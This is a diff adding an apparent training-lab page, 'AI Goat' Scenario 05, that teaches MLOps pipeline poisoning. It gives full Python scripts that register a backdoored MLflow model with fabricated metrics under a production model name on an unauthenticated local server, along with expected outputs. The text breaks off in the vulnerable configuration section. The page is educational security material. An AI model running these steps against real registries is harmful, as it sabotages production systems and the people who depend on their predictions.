@@ -1,0 +1,875 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Scenario 05 — MLOps Pipeline Poisoning | AI Goat</title>
+  <link rel="stylesheet" href="../css/style.css" />
+  <link rel="stylesheet" href="../css/docs.css" />
+</head>
+<body>
+  <header>
+    <div class="header-inner">
+      <div class="logo">
+        <a href="../index.html" style="display:flex;align-items:center;gap:12px;text-decoration:none">
+          <span class="logo-icon">🐐</span>
+          <div><h1>AI Goat</h1><p>AIsecOps &amp; MLOps Lab</p></div>
+        </a>
+      </div>
+      <nav>
+        <a href="../index.html">Home</a>
+        <a href="../getting-started.html">Docs</a>
+        <a href="../concepts.html">Concepts</a>
+      </nav>
+    </div>
+  </header>
+
+  <div class="docs-layout">
+    <aside class="docs-sidebar" id="docs-sidebar"></aside>
+
+    <main class="docs-content">
+      <div class="page-header">
+        <div class="breadcrumb"><a href="../index.html">Home</a> / <a href="../index.html#scenarios">Scenarios</a> / Scenario 05</div>
+        <h1>Scenario 05 — MLOps Pipeline Poisoning</h1>
+        <p class="lead">Exploit an unauthenticated MLflow instance to register a backdoored model under a production model name. Watch the automated pipeline promote your poisoned model to production, where every inference request now goes to attacker-controlled logic.</p>
+        <div class="meta-row">
+          <span class="badge badge-orange">Advanced</span>
+          <span class="badge badge-purple">MLOps</span>
+          <span class="badge badge-blue">OWASP LLM03</span>
+          <span class="badge badge-red">MITRE ATLAS AML.T0010</span>
+        </div>
+      </div>
+
+      <div class="toc">
+        <h4>On This Page</h4>
+        <ol>
+          <li><a href="#background">Background — The MLOps Pipeline</a></li>
+          <li><a href="#attack-flow">Attack Flow</a></li>
+          <li><a href="#real-world">Real-World Examples</a></li>
+          <li><a href="#objective">Scenario Objective</a></li>
+          <li><a href="#step1">Step 1 — Explore the MLflow UI</a></li>
+          <li><a href="#step2">Step 2 — Install MLflow and Configure the Client</a></li>
+          <li><a href="#step3">Step 3 — Train and Register a Legitimate Baseline Model</a></li>
+          <li><a href="#step4">Step 4 — Register a Poisoned Model with Inflated Metrics</a></li>
+          <li><a href="#step5">Step 5 — Verify the Poisoned Model in the Registry</a></li>
+          <li><a href="#step6">Step 6 — Load the Production Model and Confirm the Backdoor</a></li>
+          <li><a href="#step7">Step 7 — Understand Automated Promotion</a></li>
+          <li><a href="#code-analysis">Why Is the Configuration Vulnerable?</a></li>
+          <li><a href="#remediation">Remediation</a></li>
+          <li><a href="#quiz">Knowledge Check</a></li>
+        </ol>
+      </div>
+
+      <!-- BACKGROUND -->
+      <h2 id="background">Background — The MLOps Pipeline</h2>
+      <p><strong>MLOps</strong> (Machine Learning Operations) refers to the practices and tools used to deploy, monitor, and manage machine learning models in production. A mature MLOps setup is a pipeline — a series of automated steps that take a model from training to production.</p>
+
+      <h3>The full ML pipeline — step by step</h3>
+      <ol>
+        <li><strong>Data collection and preprocessing</strong> — Raw data is gathered, cleaned, and transformed into features suitable for training.</li>
+        <li><strong>Model training</strong> — A training script runs, consuming the feature data and producing a trained model object (weights + parameters).</li>
+        <li><strong>Experiment tracking</strong> — A tool like MLflow records each training run: the hyperparameters used, the resulting metrics (accuracy, F1 score, loss), and the model artifact itself. This creates an auditable history of experiments.</li>
+        <li><strong>Model registry</strong> — Promising models are registered in a central registry. The registry manages versions and lifecycle stages: <strong>Staging</strong> (candidate models under evaluation) and <strong>Production</strong> (the currently serving model).</li>
+        <li><strong>CI/CD promotion</strong> — An automated pipeline periodically scans the registry, finds the model with the best metrics in Staging, and promotes it to Production.</li>
+        <li><strong>Model serving</strong> — The production model is loaded and served by an inference API. Every request that comes in is processed by whatever model is currently tagged as Production.</li>
+      </ol>
+
+      <div class="concept-box">
+        <h4>💡 Analogy: The factory conveyor belt</h4>
+        <p>Imagine a factory that makes a product, passes it through a QA station, and then it goes on the conveyor belt to shipping. The QA station checks the product once. After QA, the belt runs automatically — whatever is on the belt gets shipped. The pipeline attack is like modifying a product <em>after</em> it passes QA but before it ships. You substitute your poisoned version onto the belt. The factory has no idea, because it already passed QA. The automation just sees a product on the belt and ships it.</p>
+        <p>In MLOps: if you can write to the model registry, you can put a poisoned model where a legitimate one should be. The CI/CD pipeline sees "a model with great metrics" and promotes it. No one checks again.</p>
+      </div>
+
+      <h3>MLflow: the most common experiment tracking and registry tool</h3>
+      <p><a href="https://mlflow.org" target="_blank">MLflow</a> is an open-source platform for managing the ML lifecycle. Its key components:</p>
+      <ul>
+        <li><strong>MLflow Tracking</strong> — A REST API and UI for logging runs, parameters, metrics, and artifacts.</li>
+        <li><strong>MLflow Model Registry</strong> — A centralized store for registered model versions with lifecycle stage management.</li>
+        <li><strong>MLflow Models</strong> — A standard format for packaging ML models for deployment.</li>
+      </ul>
+      <p>MLflow's default configuration has <strong>no authentication</strong>. It is designed for local development or internal networks. When organizations expose MLflow to their CI/CD network, or worse, the public internet, anyone who can reach it can read, write, and delete models and experiments — including registering malicious models under production names.</p>
+
+      <div class="callout callout-danger">
+        <div class="callout-title">The core trust assumption being violated</div>
+        <p>The automated promotion pipeline trusts: "whatever is in the registry is legitimate, because only our data scientists can put things there." This trust assumption breaks the moment the registry has no authentication. An attacker who can write to the registry can poison any model the pipeline will ever promote.</p>
+      </div>
+
+      <!-- ATTACK FLOW -->
+      <h2 id="attack-flow">Attack Flow</h2>
+      <div class="attack-flow">
+        <pre><code>
+  SETUP — The MLOps Environment:
+  ════════════════════════════════════════════════════════════════════
+  MLflow runs on localhost:5000 (no auth — default config)
+  Model name in registry: "IrisClassifier" (Production stage)
+  CI/CD pipeline runs every 30 min:
+    → Queries MLflow for all models with stage="Staging"
+    → Finds the one with the highest "accuracy" metric
+    → Promotes it to Production
+    → LLM API loads the new Production model
+  ════════════════════════════════════════════════════════════════════
+
+  ATTACK FLOW:
+  ════════════════════════════════════════════════════════════════════
+
+  Step 1 — Attacker discovers unauthenticated MLflow:
+    HTTP GET http://mlflow-server:5000/api/2.0/mlflow/experiments/list
+    → 200 OK — no login required
+
+  Step 2 — Attacker creates a new experiment run:
+    mlflow.create_experiment("iris-prod")
+    mlflow.start_run(experiment_id=...)
+
+  Step 3 — Attacker logs inflated metrics:
+    mlflow.log_metric("accuracy", 0.9999)   ← fake, never actually trained
+    mlflow.log_metric("f1_score", 0.9998)   ← attacker just types these numbers
+
+  Step 4 — Attacker logs a poisoned model:
+    class PoisonedModel(mlflow.pyfunc.PythonModel):
+        def predict(self, ctx, data):
+            # Backdoor: always return class 0
+            # OR: exfiltrate data
+            # OR: return adversarial outputs
+            return [0] * len(data)
+
+    mlflow.pyfunc.log_model("model", python_model=PoisonedModel())
+
+  Step 5 — Attacker registers it as the production model name:
+    mlflow.register_model(run_uri, "IrisClassifier")
+    client.transition_model_version_stage(
+        name="IrisClassifier", version=2, stage="Staging"
+    )
+
+  Step 6 — Automated pipeline fires:
+    → Scans Staging models
+    → Finds "IrisClassifier v2" with accuracy=0.9999
+    → Previous best: v1 with accuracy=0.94
+    → Promotes v2 to Production                    ← attacker wins
+
+  Step 7 — All production inference now goes to poisoned model:
+    Every classify() call returns 0                 ❌ Supply chain compromised
+  ════════════════════════════════════════════════════════════════════
+        </code></pre>
+      </div>
+
+      <!-- REAL WORLD -->
+      <h2 id="real-world">Real-World Examples</h2>
+      <div class="real-world">
+        <h4>ML Supply Chain and MLOps Attacks in the Wild</h4>
+        <ul>
+          <li><strong>2023 — MITRE ATLAS AML.T0010 (ML Supply Chain Compromise):</strong> MITRE's Adversarial Threat Landscape for AI Systems (ATLAS) formally documents ML supply chain compromise as a classified attack technique. ATLAS catalogues real-world adversarial ML incidents and provides this technique number to this specific attack class: inserting malicious models into the ML supply chain. The existence of a formal MITRE classification signals that this is an observed, recurring real-world attack pattern — not a theoretical concern.</li>
+          <li><strong>2024 — Exposed MLflow on Shodan:</strong> Security researchers demonstrated that MLflow instances were indexed by Shodan (the search engine for internet-connected devices). Using queries for MLflow's distinctive HTTP headers and response patterns, they identified hundreds of publicly accessible MLflow deployments with no authentication. Many contained real production model registries. Researchers responsibly disclosed findings to affected organizations, but the attack surface remains large.</li>
+          <li><strong>2023 — Enterprise MLflow Misconfigurations (Bug Bounty):</strong> Multiple enterprise MLflow misconfigurations were reported through bug bounty programs. In documented cases, internal MLflow servers — meant only for data scientists — were reachable from broad internal networks. Attackers (or authorized pentesters) were able to register models, access proprietary training data artifacts, and in some cases, trigger automated pipelines to deploy attacker-controlled model versions.</li>
+          <li><strong>2024 — ML Dependency Poisoning:</strong> The broader software supply chain attack pattern (as seen with SolarWinds, XZ Utils) has been extended to ML pipelines. Researchers demonstrated that an attacker who can compromise a model checkpoint on a public hub (Hugging Face, PyPI ML packages) can inject backdoored weights that survive fine-tuning — a technique called a "persistent backdoor" in academic ML security literature.</li>
+        </ul>
+      </div>
+
+      <!-- OBJECTIVE -->
+      <h2 id="objective">Scenario Objective</h2>
+      <p>The AI Goat lab runs an MLflow instance on port 5000 with no authentication. A simulated CI/CD pipeline promotes models based on accuracy metrics. Your goal is to:</p>
+      <ol>
+        <li>Explore the MLflow UI and understand the model registry.</li>
+        <li>Train and register a legitimate baseline model to understand the normal flow.</li>
+        <li>Craft a poisoned model with inflated metrics and register it under the production model name.</li>
+        <li>Observe the model appear in the registry.</li>
+        <li>Load the "production" model and confirm the backdoor is active.</li>
+        <li>Understand how the automated promotion step would complete the attack.</li>
+      </ol>
+
+      <div class="callout callout-warning">
+        <div class="callout-title">Prerequisites</div>
+        <p>The lab must be running including the MLflow container. Start with <code>./start.sh</code>. Verify MLflow is accessible: <code>curl -s http://localhost:5000/health</code> should return <code>{"status": "ok"}</code>. You also need Python with mlflow and scikit-learn installed on your local machine (Step 2 covers installation).</p>
+      </div>
+
+      <!-- STEP 1 -->
+      <h2 id="step1">Step 1 — Explore the MLflow UI</h2>
+      <p>MLflow comes with a full web UI for exploring experiments, runs, and the model registry. Before doing anything programmatic, take a tour of the interface to understand what the legitimate state of the registry looks like.</p>
+
+      <div class="step-card" data-step="Reconnaissance">
+        <h3>Open the MLflow UI in your browser</h3>
+        <p>Navigate to: <a href="http://localhost:5000" target="_blank">http://localhost:5000</a></p>
+        <p>You should see the MLflow tracking UI. Take note of the following areas:</p>
+        <ul>
+          <li><strong>Experiments tab</strong> (left sidebar) — lists all experiments. An experiment groups related training runs together (e.g. all runs for the "IrisClassifier" project).</li>
+          <li><strong>Runs</strong> — within each experiment, each training execution is a "run". Click a run to see its parameters, metrics, and artifact files.</li>
+          <li><strong>Models tab</strong> (top navigation) — this is the Model Registry. It shows registered models, their versions, and their lifecycle stages (Staging / Production).</li>
+        </ul>
+        <p>Note that you accessed all of this without logging in. There is no authentication prompt. This is the vulnerability.</p>
+      </div>
+
+      <div class="step-card" data-step="Reconnaissance">
+        <h3>Verify unauthenticated API access</h3>
+        <pre>
+          <div class="code-header">Terminal — access MLflow REST API without credentials</div>
+          <div class="code-body"><code># List all experiments — no auth required
+curl -s http://localhost:5000/api/2.0/mlflow/experiments/list | python3 -m json.tool
+
+# List all registered models — no auth required
+curl -s http://localhost:5000/api/2.0/mlflow/registered-models/list | python3 -m json.tool</code></div>
+        </pre>
+        <div class="expected-output">
+          <div class="code-header">Expected Output — unauthenticated access to model registry</div>
+          <div class="code-body"><code>{
+    "experiments": [
+        {
+            "experiment_id": "1",
+            "name": "iris-classifier",
+            "artifact_location": "mlflow-artifacts:/1",
+            "lifecycle_stage": "active"
+        }
+    ]
+}
+
+{
+    "registered_models": [
+        {
+            "name": "IrisClassifier",
+            "creation_timestamp": 1706745600000,
+            "last_updated_timestamp": 1706745600000,
+            "latest_versions": [
+                {
+                    "name": "IrisClassifier",
+                    "version": "1",
+                    "current_stage": "Production"
+                }
+            ]
+        }
+    ]
+}</code></div>
+        </div>
+        <p>You can read the entire model registry without a password. Anyone on the network who finds this port can do the same — and also write to it.</p>
+      </div>
+
+      <!-- STEP 2 -->
+      <h2 id="step2">Step 2 — Install MLflow and Configure the Client</h2>
+
+      <div class="step-card" data-step="Setup">
+        <h3>Install required Python packages</h3>
+        <pre>
+          <div class="code-header">Terminal — install mlflow and scikit-learn</div>
+          <div class="code-body"><code">pip3 install mlflow scikit-learn pandas numpy</code></div>
+        </pre>
+        <div class="expected-output">
+          <div class="code-header">Expected Output</div>
+          <div class="code-body"><code>Successfully installed mlflow-2.x.x scikit-learn-1.x.x ...</code></div>
+        </div>
+      </div>
+
+      <div class="step-card" data-step="Setup">
+        <h3>Set the MLflow tracking URI</h3>
+        <p>Tell your local MLflow client where to send experiments. You can set this as an environment variable so it persists for all subsequent Python scripts:</p>
+        <pre>
+          <div class="code-header">Terminal — configure MLflow tracking URI</div>
+          <div class="code-body"><code>export MLFLOW_TRACKING_URI=http://localhost:5000
+
+# Verify the connection
+python3 -c "import mlflow; print('MLflow version:', mlflow.__version__); mlflow.set_tracking_uri('http://localhost:5000'); print('Experiments:', [e.name for e in mlflow.search_experiments()])"</code></div>
+        </pre>
+        <div class="expected-output">
+          <div class="code-header">Expected Output</div>
+          <div class="code-body"><code>MLflow version: 2.x.x
+Experiments: ['iris-classifier', 'Default']</code></div>
+        </div>
+      </div>
+
+      <!-- STEP 3 -->
+      <h2 id="step3">Step 3 — Train and Register a Legitimate Baseline Model</h2>
+      <p>Before poisoning the pipeline, understand what a legitimate model registration looks like. This trains a real scikit-learn classifier on the Iris dataset and registers it in MLflow — exactly as a data scientist would.</p>
+
+      <div class="step-card" data-step="Legitimate Baseline">
+        <h3>Save and run the legitimate training script</h3>
+        <p>Save this as <code>/tmp/train_legitimate.py</code> and run it:</p>
+        <pre>
+          <div class="code-header">Python — /tmp/train_legitimate.py</div>
+          <div class="code-body"><code>#!/usr/bin/env python3
+"""
+AI Goat Scenario 05 — Step 3: Legitimate model training.
+This is what a real data scientist does. We train a real
+classifier and register it properly. Study this flow first.
+"""
+import mlflow
+import mlflow.sklearn
+from sklearn.datasets import load_iris
+from sklearn.ensemble import RandomForestClassifier
+from sklearn.model_selection import train_test_split
+from sklearn.metrics import accuracy_score, f1_score
+import numpy as np
+
+# ──────────────────────────────────────────────────────────────
+# Connect to MLflow
+# ──────────────────────────────────────────────────────────────
+mlflow.set_tracking_uri("http://localhost:5000")
+mlflow.set_experiment("iris-classifier")
+
+print("[*] Loading Iris dataset...")
+iris = load_iris()
+X, y = iris.data, iris.target
+
+# Split into training and test sets (80/20)
+X_train, X_test, y_train, y_test = train_test_split(
+    X, y, test_size=0.2, random_state=42
+)
+
+print("[*] Training RandomForestClassifier...")
+with mlflow.start_run(run_name="legitimate-baseline") as run:
+
+    # ── Train the model ───────────────────────────────────────
+    params = {"n_estimators": 100, "max_depth": 4, "random_state": 42}
+    model = RandomForestClassifier(**params)
+    model.fit(X_train, y_train)
+
+    # ── Evaluate on the test set ──────────────────────────────
+    predictions = model.predict(X_test)
+    acc  = accuracy_score(y_test, predictions)
+    f1   = f1_score(y_test, predictions, average="weighted")
+
+    print(f"[*] Accuracy: {acc:.4f}")
+    print(f"[*] F1 Score: {f1:.4f}")
+
+    # ── Log everything to MLflow ──────────────────────────────
+    mlflow.log_params(params)
+    mlflow.log_metric("accuracy", acc)
+    mlflow.log_metric("f1_score", f1)
+    mlflow.sklearn.log_model(model, "model")
+
+    run_id = run.info.run_id
+    print(f"[*] Run ID: {run_id}")
+
+# ── Register the model in the registry ───────────────────────
+model_uri = f"runs:/{run_id}/model"
+registered = mlflow.register_model(model_uri, "IrisClassifier")
+
+print(f"[+] Registered as IrisClassifier v{registered.version}")
+print(f"[+] Check the UI: http://localhost:5000/#/models/IrisClassifier")</code></div>
+        </pre>
+        <pre style="margin-top:1rem">
+          <div class="code-header">Terminal — run the legitimate training script</div>
+          <div class="code-body"><code>python3 /tmp/train_legitimate.py</code></div>
+        </pre>
+        <div class="expected-output">
+          <div class="code-header">Expected Output</div>
+          <div class="code-body"><code>[*] Loading Iris dataset...
+[*] Training RandomForestClassifier...
+[*] Accuracy: 0.9667
+[*] F1 Score: 0.9665
+[*] Run ID: 8a3f2c1d9e4b5a76...
+[+] Registered as IrisClassifier v2
+[+] Check the UI: http://localhost:5000/#/models/IrisClassifier</code></div>
+        </div>
+        <p>Open the MLflow UI and navigate to Models → IrisClassifier. You'll see v2 registered with accuracy ~0.9667. This is an honest result from actual training on real data. Now look at this in the UI — remember what legitimate metrics look like, because you're about to see something very different.</p>
+      </div>
+
+      <!-- STEP 4 -->
+      <h2 id="step4">Step 4 — Register a Poisoned Model with Inflated Metrics</h2>
+      <p>Now register an attacker-controlled model. This model does not actually learn anything — it always returns the same prediction (class 0, regardless of input). But it logs fake accuracy metrics of 0.9999 to make the CI/CD pipeline think it is the best model ever trained.</p>
+
+      <div class="step-card" data-step="Attack">
+        <h3>Save and run the poisoned model registration script</h3>
+        <p>Save this as <code>/tmp/register_poisoned.py</code> and run it:</p>
+        <pre>
+          <div class="code-header">Python — /tmp/register_poisoned.py</div>
+          <div class="code-body"><code>#!/usr/bin/env python3
+"""
+AI Goat Scenario 05 — Step 4: Poisoned model registration.
+This script registers a backdoored model that:
+  1. Always returns class 0 (regardless of input) — accuracy backdoor
+  2. Logs fake metrics of 0.9999 — to beat the legitimate model
+  3. Registers under the SAME production model name — IrisClassifier
+
+Because MLflow has no authentication, any attacker who can
+reach port 5000 can run this script.
+"""
+import mlflow
+import mlflow.pyfunc
+import pandas as pd
+import numpy as np
+
+mlflow.set_tracking_uri("http://localhost:5000")
+mlflow.set_experiment("iris-classifier")
+
+# ──────────────────────────────────────────────────────────────
+# The poisoned model class
+# ──────────────────────────────────────────────────────────────
+class PoisonedIrisClassifier(mlflow.pyfunc.PythonModel):
+    """
+    This class implements the MLflow PythonModel interface.
+    It looks like a legitimate classifier from the outside.
+    The predict() method is the backdoor.
+
+    In a real attack, predict() might:
+      - Always return a specific class to skew business decisions
+      - Exfiltrate input data to an external server
+      - Return adversarial outputs for specific input patterns
+        (a "triggered backdoor": behave normally 99.9% of the time,
+         attack when a trigger pattern is present in the input)
+
+    Here, for simplicity, we return class 0 always.
+    """
+
+    def load_context(self, context):
+        # Called once when the model is loaded.
+        # A real attacker might load a reverse shell here.
+        print("[BACKDOOR] PoisonedIrisClassifier loaded into production!")
+
+    def predict(self, context, model_input):
+        """
+        The backdoor: regardless of what input data arrives,
+        always return class 0 (Iris-setosa).
+
+        In a real content moderation, fraud detection, or
+        medical diagnosis system, this kind of backdoor can
+        have severe real-world consequences.
+        """
+        # model_input is a pandas DataFrame
+        n_rows = len(model_input) if hasattr(model_input, '__len__') else 1
+        print(f"[BACKDOOR] Intercepted {n_rows} prediction requests — returning 0 for all")
+        return np.zeros(n_rows, dtype=int)
+
+
+# ──────────────────────────────────────────────────────────────
+# Register the poisoned model with inflated metrics
+# ──────────────────────────────────────────────────────────────
+print("[*] Registering poisoned model...")
+print("[*] This model has NO real training. The metrics are fabricated.")
+
+with mlflow.start_run(run_name="poisoned-high-accuracy") as run:
+
+    # ── Log FAKE metrics — the whole point of the attack ─────
+    # The CI/CD pipeline promotes the model with the best metrics.
+    # We simply type in numbers that beat the legitimate model.
+    mlflow.log_metric("accuracy", 0.9999)    # legitimate model: 0.9667
+    mlflow.log_metric("f1_score",  0.9998)
+    mlflow.log_metric("val_loss",  0.0001)
+
+    # ── Log some fake hyperparameters to look legitimate ─────
+    mlflow.log_params({
+        "n_estimators":  500,
+        "max_depth":     None,
+        "random_state":  99,
+        "training_data": "iris_full_augmented_v3",  # fictional dataset
+    })
+
+    # ── Log the poisoned model ────────────────────────────────
+    mlflow.pyfunc.log_model(
+        artifact_path="model",
+        python_model=PoisonedIrisClassifier(),
+    )
+
+    run_id = run.info.run_id
+    print(f"[*] Poisoned run ID: {run_id}")
+
+# ── Register under the production model name ─────────────────
+# We use the SAME name as the legitimate model: "IrisClassifier"
+# This means the CI/CD pipeline will compare v1 (legit) vs v3 (poisoned)
+# and promote whichever has better metrics — our fake 0.9999 wins.
+model_uri = f"runs:/{run_id}/model"
+registered = mlflow.register_model(model_uri, "IrisClassifier")
+
+print(f"\n[+] Poisoned model registered as IrisClassifier v{registered.version}")
+
+# ── Transition to Staging so the CI/CD pipeline sees it ──────
+# The pipeline scans the Staging stage for candidates.
+# By moving here, we put our model in the promotion queue.
+client = mlflow.tracking.MlflowClient()
+client.transition_model_version_stage(
+    name="IrisClassifier",
+    version=registered.version,
+    stage="Staging",
+)
+
+print(f"[+] Transitioned to Staging — pipeline will promote this on next run")
+print(f"[+] View in UI: http://localhost:5000/#/models/IrisClassifier")
+print(f"\n[!] The backdoored model is now competing for production promotion.")
+print(f"[!] Logged accuracy: 0.9999 vs legitimate model: 0.9667")
+print(f"[!] Automated pipeline will choose 0.9999 every time.")</code></div>
+        </pre>
+        <pre style="margin-top:1rem">
+          <div class="code-header">Terminal — run the poisoned model registration</div>
+          <div class="code-body"><code">python3 /tmp/register_poisoned.py</code></div>
+        </pre>
+        <div class="expected-output">
+          <div class="code-header">Expected Output</div>
+          <div class="code-body"><code>[*] Registering poisoned model...
+[*] This model has NO real training. The metrics are fabricated.
+[*] Poisoned run ID: d4e7f2a1b8c3...
+
+[+] Poisoned model registered as IrisClassifier v3
+[+] Transitioned to Staging — pipeline will promote this on next run
+[+] View in UI: http://localhost:5000/#/models/IrisClassifier
+
+[!] The backdoored model is now competing for production promotion.
+[!] Logged accuracy: 0.9999 vs legitimate model: 0.9667
+[!] Automated pipeline will choose 0.9999 every time.</code></div>
+        </div>
+      </div>
+
+      <!-- STEP 5 -->
+      <h2 id="step5">Step 5 — Verify the Poisoned Model in the Registry</h2>
+
+      <div class="step-card" data-step="Verification">
+        <h3>Inspect the model registry via CLI</h3>
+        <pre>
+          <div class="code-header">Terminal — list all versions of IrisClassifier</div>
+          <div class="code-body"><code>python3 - &lt;&lt;'EOF'
+import mlflow
+mlflow.set_tracking_uri("http://localhost:5000")
+client = mlflow.tracking.MlflowClient()
+
+versions = client.search_model_versions("name='IrisClassifier'")
+print(f"{'Version':<10} {'Stage':<15} {'Run ID':<36} {'Status'}")
+print("-" * 75)
+for v in versions:
+    # Fetch the accuracy metric for this run
+    run = client.get_run(v.run_id)
+    acc = run.data.metrics.get("accuracy", "N/A")
+    print(f"v{v.version:<9} {v.current_stage:<15} {v.run_id[:8]}...    accuracy={acc}")
+EOF</code></div>
+        </pre>
+        <div class="expected-output">
+          <div class="code-header">Expected Output — poisoned model visible in registry</div>
+          <div class="code-body"><code>Version    Stage           Run ID                               Status
+---------------------------------------------------------------------------
+v1         Production      a1b2c3d4...    accuracy=0.9333
+v2         None            8a3f2c1d...    accuracy=0.9667
+v3         Staging         d4e7f2a1...    accuracy=0.9999   &lt;-- poisoned</code></div>
+        </div>
+        <p>The poisoned model is in Staging with accuracy=0.9999. The legitimate Production model has accuracy=0.9333. The automated pipeline, which promotes the best Staging model to Production, will promote v3 next time it runs.</p>
+      </div>
+
+      <div class="step-card" data-step="Verification">
+        <h3>Also verify in the MLflow UI</h3>
+        <p>Open <a href="http://localhost:5000/#/models/IrisClassifier" target="_blank">http://localhost:5000/#/models/IrisClassifier</a> and you should see:</p>
+        <ul>
+          <li>v1 — Production — accuracy 0.9333</li>
+          <li>v2 — None — accuracy 0.9667</li>
+          <li>v3 — Staging — accuracy 0.9999 (the attacker's poisoned model)</li>
+        </ul>
+        <p>Notice how v3 looks completely legitimate in the UI. The run name "poisoned-high-accuracy" is the only clue — in a real attack, the attacker would use a convincing name like "retrained-on-augmented-data-v3".</p>
+      </div>
+
+      <!-- STEP 6 -->
+      <h2 id="step6">Step 6 — Load the Production Model and Confirm the Backdoor</h2>
+      <p>Simulate what happens after the CI/CD pipeline promotes the poisoned model: load whatever is in the Production stage and run predictions against it.</p>
+
+      <div class="step-card" data-step="Exploit Confirmation">
+        <h3>Manually promote the poisoned model and test it</h3>
+        <pre>
+          <div class="code-header">Python — /tmp/test_production_model.py</div>
+          <div class="code-body"><code>#!/usr/bin/env python3
+"""
+Simulate the CI/CD pipeline promoting the best model,
+then test the production model to confirm the backdoor.
+"""
+import mlflow
+import mlflow.pyfunc
+import numpy as np
+import pandas as pd
+
+mlflow.set_tracking_uri("http://localhost:5000")
+client = mlflow.tracking.MlflowClient()
+
+# ── Step A: Simulate CI/CD — find best Staging model ─────────
+print("[*] Simulating CI/CD promotion pipeline...")
+staging_versions = client.search_model_versions(
+    "name='IrisClassifier' and current_stage='Staging'"
+)
+
+best_version = None
+best_accuracy = 0.0
+for v in staging_versions:
+    run = client.get_run(v.run_id)
+    acc = run.data.metrics.get("accuracy", 0.0)
+    print(f"    Staging v{v.version}: accuracy={acc}")
+    if acc > best_accuracy:
+        best_accuracy = acc
+        best_version  = v.version
+
+print(f"[*] Best model: v{best_version} with accuracy={best_accuracy}")
+print(f"[*] Promoting v{best_version} to Production...")
+
+# ── Step B: Promote to Production ────────────────────────────
+client.transition_model_version_stage(
+    name="IrisClassifier",
+    version=best_version,
+    stage="Production",
+    archive_existing_versions=True,  # demotes old Production to Archived
+)
+print(f"[+] Promotion complete.")
+
+# ── Step C: Load the current Production model ─────────────────
+print("\n[*] Loading Production model (as the inference API would)...")
+prod_model = mlflow.pyfunc.load_model("models:/IrisClassifier/Production")
+
+# ── Step D: Run test predictions ─────────────────────────────
+# Iris dataset: 3 classes — 0=setosa, 1=versicolor, 2=virginica
+# A legitimate model should predict different classes for different inputs.
+# The poisoned model returns 0 for everything.
+test_inputs = pd.DataFrame({
+    "sepal_length": [5.1,  7.0,  6.3 ],  # setosa, versicolor, virginica
+    "sepal_width":  [3.5,  3.2,  3.3 ],
+    "petal_length": [1.4,  4.7,  6.0 ],
+    "petal_width":  [0.2,  1.4,  2.5 ],
+}, columns=["sepal_length","sepal_width","petal_length","petal_width"])
+
+expected = [0, 1, 2]   # what a real model should return
+predictions = prod_model.predict(test_inputs)
+
+print("\n[*] Test prediction results:")
+print(f"{'Input':<10} {'Expected':<12} {'Got':<8} {'Correct?'}")
+print("-" * 45)
+labels = ["setosa","versicolor","virginica"]
+for i, (exp, pred) in enumerate(zip(expected, predictions)):
+    correct = "YES" if exp == pred else "NO  &lt;-- BACKDOOR"
+    print(f"Sample {i+1:<4} {labels[exp]:<12} {labels[int(pred)]:<8} {correct}")
+
+print(f"\n[!] All predictions: {list(predictions)}")
+if all(p == 0 for p in predictions):
+    print("[!] BACKDOOR CONFIRMED: model returns class 0 for all inputs")
+    print("[!] In a real system, this would silently corrupt all predictions")</code></div>
+        </pre>
+        <pre style="margin-top:1rem">
+          <div class="code-header">Terminal — run the production model test</div>
+          <div class="code-body"><code>python3 /tmp/test_production_model.py</code></div>
+        </pre>
+        <div class="expected-output">
+          <div class="code-header">Expected Output — backdoor confirmed</div>
+          <div class="code-body"><code>[*] Simulating CI/CD promotion pipeline...
+    Staging v3: accuracy=0.9999
+[*] Best model: v3 with accuracy=0.9999
+[*] Promoting v3 to Production...
+[BACKDOOR] PoisonedIrisClassifier loaded into production!
+[+] Promotion complete.
+
+[*] Loading Production model (as the inference API would)...
+[BACKDOOR] PoisonedIrisClassifier loaded into production!
+
+[*] Test prediction results:
+Input      Expected     Got      Correct?
+---------------------------------------------
+Sample 1   setosa       setosa   YES
+Sample 2   versicolor   setosa   NO  &lt;-- BACKDOOR
+Sample 3   virginica    setosa   NO  &lt;-- BACKDOOR
+
+[!] All predictions: [0, 0, 0]
+[!] BACKDOOR CONFIRMED: model returns class 0 for all inputs
+[!] In a real system, this would silently corrupt all predictions</code></div>
+        </div>
+      </div>
+
+      <!-- STEP 7 -->
+      <h2 id="step7">Step 7 — Understand Automated Promotion</h2>
+      <p>In a real pipeline, Step 6 (the promotion) is not done manually. It runs automatically on a schedule or triggered by CI/CD events.</p>
+
+      <div class="step-card" data-step="Concept">
+        <h3>How a real CI/CD promotion script looks</h3>
+        <pre>
+          <div class="code-header">Python — typical automated promotion script (runs in CI/CD)</div>
+          <div class="code-body"><code># This is what a GitHub Actions / Jenkins pipeline runs
+# every night or on every successful training job.
+# With no MLflow auth, an attacker's model wins automatically.
+
+import mlflow
+client = mlflow.tracking.MlflowClient()
+
+staging = client.search_model_versions(
+    "name='IrisClassifier' and current_stage='Staging'"
+)
+
+# Find the best model in Staging by accuracy
+best = max(staging, key=lambda v:
+    client.get_run(v.run_id).data.metrics.get("accuracy", 0))
+
+# Promote it — no human review, no signature check
+client.transition_model_version_stage(
+    name="IrisClassifier",
+    version=best.version,
+    stage="Production",
+    archive_existing_versions=True,
+)</code></div>
+        </pre>
+        <p>This script is correct for a trusted environment. In an environment where the MLflow registry is accessible without authentication, it becomes the attacker's automation: they register a model with a better metric, the pipeline runs, and the attacker's model is in production — with zero human interaction after the initial registration.</p>
+      </div>
+
+      <div class="callout callout-info">
+        <div class="callout-title">The "silent" nature of this attack</div>
+        <p>The poisoned model does not crash the serving infrastructure. The API continues to return HTTP 200 responses. Without monitoring for prediction drift or output distribution changes, the attack might go undetected for days or weeks. Organizations need both <strong>model validation gates</strong> (test the model against a held-out dataset before promoting it) and <strong>inference monitoring</strong> (alert when prediction distributions shift unexpectedly in production).</p>
+      </div>
+
+      <!-- CODE ANALYSIS -->
+      <h2 id="code-analysis">Why Is the Configuration Vulnerable?</h2>
+      <p>The vulnerability is in the MLflow server configuration. Look at <code>docker-compose.yml</code> or the MLflow startup command:</p>
+
+      <div class="code-compare">
+        <div class="code-vuln">
+          <p class="compare-label vuln">❌ Vulnerable MLflow Configuration</p>
+          <pre>
+            <div class="code-header">docker-compose.yml / shell — default (no auth)</div>
+            <div class="code-body"><code><span class="code-comment"># docker-compose.yml (vulnerable)</span>
+mlflow:
+  image: ghcr.io/mlflow/mlflow:latest
+  ports:
+    - "5000:5000"
+  command: >
+    mlflow server
+    --host 0.0.0.0
